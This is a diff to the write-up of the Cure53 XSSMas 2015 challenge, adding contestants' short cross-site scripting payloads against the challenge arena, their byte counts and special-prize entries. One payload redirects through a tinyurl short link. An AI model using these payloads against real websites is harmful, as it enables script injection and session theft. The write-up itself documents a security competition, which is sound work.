@@ -2,9 +2,9 @@
 
 This is the writeup of the Cure53 XSSMas Challenge '15. Shown below is the source code of the challenge arena, a high-level explanation of what steps were necessary to solve it and a list of evil bits we implemented to make the contestants lives a bit harder. 
 
-We will further of course show the submissions, crown the winners and bathe them in glory and fame as every year.
+We will further of course show the submissions, crown the winners and bathe them in glory and fame as we do every year and will do, if the world keeps turning.
 
-The challenge was curated by [@0x6D6172696F](https://twitter.com/0x6D6172696F) and [@filedescriptor](https://twitter.com/filedescriptor). An overall of 2.500,00 EUR will be paid out to the winners. The challenge was hosted by [@cure53berlin](https://twitter.com/cure53berlin)
+The challenge was curated by [@0x6D6172696F](https://twitter.com/0x6D6172696F), [@mmrupp](https://twitter.com/mmrupp) and [@filedescriptor](https://twitter.com/filedescriptor). An overall of 2.500,00 EUR will be paid out to the winners. The challenge was hosted by [@cure53berlin](https://twitter.com/cure53berlin)
 
 Over the course of the challenge, an overall of 1.882 messages was exchanged between the curators. Several hundred mails, DMs and chat messages were exchanged between curators and contestants. The planning and implementation of the challenge started on December 11th, 2015. 
 
@@ -552,18 +552,41 @@ What we wanted you to do, is essentially the following:
 
 Now for the most interesting part. The submissions of our fellow contestants. We'll show them in the order of length, starting with the winning vectors:
 
-### Pepe Vila, 135 bytes, Chrome, no user interaction
+### Pepe Vila, reached a 135 bytes, Chrome, no user interaction of course
 
 ```javascript
-
+'style=transition:1s+id=x+onwebkittransitionend=oncut=`<script>`?alert(URL):location=[`index3/index2.php`,all[57].src,URL]+tabindex=1#x
 ```
 
-### Gabor Molnar, 136 bytes, Chrome, no user interaction
+### Gabor Molnar, reached 136 bytes, Chrome, no user interaction
 
 ```javascript
-
+'on<script>focus=location=[`index3/index2.php`,all[57].src,URL.split`/`.join`transition`]+on//cut=alert(URL)+style=/:1+id=x+tabindex=0#x
 ```
 
+### phiber
+```javascript
+'on<script>focus=location=[`index3/index2.php`,all[58].src,URL.replace(/\//g,`transition`)]+on/unload=alert(URL)+id=a+style=/:1s+tabindex=1#a
+```
+
+### Ben Hayak
+
+```javascript
+'onfocus=location=`<script>index3/index2.php${all[58].src}%26xss='ontransitionunload='alert(URL)'`%2bURL+id=b+style=transition:1s+tabindex=0#b
+```
+
+### Masato Kinugawa
+```javascript
+k/index2.php'o<script>nfocus=location=`index3/${all[56].src}%26xss='onanimationcut='alert(location)%26css=*{animation:a}@keyframes%2Ba{`+id=a+tabindex=0#a
+```
+
+### Jontransitiuon Muller (very funny :P)
+```javascript
+'onfocus<script>=location.href="//tinyurl.com/zr5n38y?%2526"%2bscripts[0].src.slice(42)%2b"%23x"+id=x+tabindex=1#x
+```
+```javascript
+'onanimationcut=alert(location)+id=x+tabindex=0&css=*{animation-name:a}@keyframes+a{} #85
+```
 ## Special Prizes
 
 Some of the submissions we received were so cool, that we decided to award special prizes for them (250 EUR each). Those went to:
@@ -582,6 +605,14 @@ Pepe tried to trick us into believing, that it's fine that the first alert pops 
     +x{"]#x
 ```
 Oren was causing an error in `token.php` by using an overlong path name. That caused the challenge setup to misbehave and allow him for a very short submission - if only the parameter payload would be counted. We decided, that we should also count his extra payload. So he didn't win the shortest vector but for sure an award for creativity. Very very cool idea!
+
+### Gabor Molnar
+
+```javascript
+'onwebkittransitionend=oncut=`<script>`?alert(URL):location=[`index3/index2.php`,all[59].src,URL]+style=transition:1+id=x+tabindex=0#x
+```
+
+This one is only 134 bytes and it works on Safari. First we were like "Aaah, could be valid" but then we realized, that Safari is not explicitly mentioned in the rules. Anyway - special prize it is!
 
 ## Closing Notes
 
